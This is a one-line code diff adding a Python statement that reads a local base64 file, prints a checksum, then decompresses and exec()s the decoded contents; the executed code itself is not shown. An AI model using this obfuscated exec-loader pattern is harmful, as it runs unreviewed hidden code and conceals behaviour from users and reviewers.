@@ -1,0 +1,1 @@
+import base64,zlib,hashlib;d=open('/content/r2.b64').read();print(len(d),hashlib.md5(d.encode()).hexdigest()[:8]);exec(zlib.decompress(base64.b64decode(d)).decode())
